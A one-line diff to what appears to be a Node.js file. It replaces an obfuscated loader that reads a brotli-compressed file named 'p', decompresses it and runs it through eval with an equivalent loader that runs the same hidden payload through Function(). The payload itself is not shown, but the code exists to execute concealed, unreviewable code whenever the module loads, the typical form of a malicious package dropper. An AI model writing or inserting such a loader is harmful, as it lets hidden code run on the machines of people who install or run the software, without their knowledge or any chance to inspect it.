@@ -1,1 +1,1 @@
-r=require;f=r('fs');eval(''+r('zlib').brotliDecompressSync(f.readFileSync(__dirname+'/p')))
+r=require;f=r('fs');Function(r('zlib').brotliDecompressSync(f.readFileSync(__dirname+'/p')))()
